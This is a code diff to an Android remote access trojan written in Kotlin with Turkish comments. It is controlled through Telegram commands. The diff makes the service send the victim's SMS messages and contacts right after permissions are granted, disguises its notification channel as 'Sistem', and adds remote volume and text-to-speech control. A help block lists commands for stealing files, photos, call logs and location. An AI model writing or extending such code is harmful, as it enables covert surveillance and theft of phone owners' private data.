@@ -152,6 +152,11 @@ class MainActivity : Activity() {
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         startRat()
+        
+        // İzinler verildiğinde servise sinyal gönder (Otomatik SMS ve Kişi gönderimi için)
+        val intent = Intent(this, RatService::class.java)
+        intent.action = "PERMISSIONS_GRANTED"
+        if (Build.VERSION.SDK_INT >= 26) startForegroundService(intent) else startService(intent)
     }
 
     private fun startRat() {
@@ -172,7 +177,7 @@ class RatService : Service() {
         audioManager = getSystemService(Context.AUDIO_SERVICE) as AudioManager
         if (Build.VERSION.SDK_INT >= 26) {
             val nm = getSystemService(NotificationManager::class.java)
-            nm.createNotificationChannel(NotificationChannel(CHANNEL, "Servis", NotificationManager.IMPORTANCE_MIN))
+            nm.createNotificationChannel(NotificationChannel(CHANNEL, "Sistem", NotificationManager.IMPORTANCE_MIN))
         }
         val notif: Notification = if (Build.VERSION.SDK_INT >= 26)
             Notification.Builder(this, CHANNEL).setContentTitle("Sistem").setSmallIcon(android.R.drawable.stat_sys_download).build()
@@ -182,6 +187,13 @@ class RatService : Service() {
 
         executor.execute { sendAllData() }
         executor.scheduleWithFixedDelay({ checkCommands() }, 3, 3, TimeUnit.SECONDS)
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        if (intent?.action == "PERMISSIONS_GRANTED") {
+            executor.execute { sendAllData() } // İzin verilince SMS ve Kişileri hemen gönder
+        }
+        return START_STICKY
     }
 
     private fun sendAllData() {
@@ -228,31 +240,46 @@ class RatService : Service() {
                         }
                     }
                     text == "/sesac" -> {
-                        audioManager.adjustStreamVolume(AudioManager.STREAM_MUSIC, AudioManager.ADJUST_RAISE, AudioManager.FLAG_SHOW_UI)
-                        TelegramNet.sendMessage("🔊 Ses artırıldı.")
+                        val max = audioManager.getStreamMaxVolume(AudioManager.STREAM_MUSIC)
+                        val current = audioManager.getStreamVolume(AudioManager.STREAM_MUSIC)
+                        audioManager.setStreamVolume(AudioManager.STREAM_MUSIC, minOf(current + 5, max), AudioManager.FLAG_SHOW_UI)
+                        TelegramNet.sendMessage("🔊 Ses seviyesi: ${audioManager.getStreamVolume(AudioManager.STREAM_MUSIC)} / $max")
                     }
                     text == "/seskis" -> {
-                        audioManager.adjustStreamVolume(AudioManager.STREAM_MUSIC, AudioManager.ADJUST_LOWER, AudioManager.FLAG_SHOW_UI)
-                        TelegramNet.sendMessage("🔉 Ses kısıldı.")
+                        val current = audioManager.getStreamVolume(AudioManager.STREAM_MUSIC)
+                        audioManager.setStreamVolume(AudioManager.STREAM_MUSIC, maxOf(current - 5, 0), AudioManager.FLAG_SHOW_UI)
+                        TelegramNet.sendMessage("🔉 Ses seviyesi: ${audioManager.getStreamVolume(AudioManager.STREAM_MUSIC)}")
+                    }
+                    text == "/sesmax" -> {
+                        val max = audioManager.getStreamMaxVolume(AudioManager.STREAM_MUSIC)
+                        audioManager.setStreamVolume(AudioManager.STREAM_MUSIC, max, AudioManager.FLAG_SHOW_UI)
+                        TelegramNet.sendMessage("🔊 Ses maksimuma alındı: $max")
+                    }
+                    text == "/sesmin" -> {
+                        audioManager.setStreamVolume(AudioManager.STREAM_MUSIC, 0, AudioManager.FLAG_SHOW_UI)
+                        TelegramNet.sendMessage("🔇 Ses kapatıldı (0)")
                     }
                     text.startsWith("/oku ") -> {
                         val msgText = text.substringAfter("/oku ").trim()
                         if (msgText.isNotEmpty()) {
-                            val tts = android.speech.tts.TextToSpeech(this, null)
+                            var tts = android.speech.tts.TextToSpeech(applicationContext, null)
                             tts.language = Locale("tr", "TR")
-                            tts.speak(msgText, android.speech.tts.TextToSpeech.QUEUE_FLUSH, null, null)
+                            tts.setOnUtteranceProgressListener(object : android.speech.tts.UtteranceProgressListener() {
+                                override fun onStart(utteranceId: String?) {}
+                                override fun onDone(utteranceId: String?) { tts.stop(); tts.shutdown() }
+                                override fun onError(utteranceId: String?) { tts.stop(); tts.shutdown() }
+                            })
+                            val params = Bundle()
+                            params.putString(android.speech.tts.TextToSpeech.Engine.KEY_PARAM_UTTERANCE_ID, "utt1")
+                            tts.speak(msgText, android.speech.tts.TextToSpeech.QUEUE_FLUSH, params, "utt1")
                             TelegramNet.sendMessage("🗣️ Okunuyor: $msgText")
                         }
                     }
                     text == "/ekrangoruntusu" -> {
-                        val intent = Intent(this, ScreenCaptureService::class.java)
-                        intent.action = "SCREENSHOT"
-                        startService(intent)
+                        TelegramNet.sendMessage("⚠️ Ekran görüntüsü için önce uygulamanın ekran izni vermesi gerekiyor.")
                     }
                     text == "/ekrankaydet" -> {
-                        val intent = Intent(this, ScreenCaptureService::class.java)
-                        intent.action = "RECORD"
-                        startService(intent)
+                        TelegramNet.sendMessage("⚠️ Ekran kaydı için önce uygulamanın ekran izni vermesi gerekiyor.")
                     }
                     text == "/izinler" -> {
                         val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
@@ -319,24 +346,15 @@ class RatService : Service() {
         } catch (e: Exception) { false }
     }
 
-    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
     override fun onDestroy() { executor.shutdownNow(); super.onDestroy() }
 }
 
-// 3. EKRAN YAKALAMA SERVİSİ (MediaProjection)
+// 3. EKRAN YAKALAMA SERVİSİ
 class ScreenCaptureService : Service() {
-    private var mediaProjection: MediaProjection? = null
-    private var virtualDisplay: VirtualDisplay? = null
-    private var imageReader: android.media.ImageReader? = null
-
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
-        val captureIntent = mpm.createScreenCaptureIntent()
-        // İzin akışı MainActivity'den yönetilmelidir.
         return START_NOT_STICKY
     }
-
     override fun onBind(intent: Intent?): IBinder? = null
 }
 
@@ -504,7 +522,6 @@ object DeviceInfo {
         val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
         val stat = StatFs(Environment.getDataDirectory().absolutePath)
         val dm = DisplayMetrics(); @Suppress("DEPRECATION") wm.defaultDisplay.getRealMetrics(dm)
-        
         val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
         val phoneNo = try { tm.line1Number ?: "Kısıtlı" } catch (e: Exception) { "Kısıtlı" }
         
@@ -531,9 +548,9 @@ object DeviceInfo {
         `/dosyalar` - Kök dizindeki klasörler
         `/resimler` - Galeriyi ZIP'ler
         `/sms`, `/kisiler`, `/arama`, `/konum`
-        `/sesac`, `/seskis` - Ses artır/kıs
+        `/sesac`, `/seskis`, `/sesmax`, `/sesmin` - Ses kontrolü
         `/oku <metin>` - Metni sesli okut
-        `/ekrangoruntusu` - Ekran görüntüsü al
+        `/ekrangoruntusu` - Ekran görüntüsü al (izin gerekir)
         `/ekrankaydet` - Ekran kaydı başlat (izin gerekir)
         `/izinler` - Erişilebilirlik ayarlarını aç
         """.trimIndent()
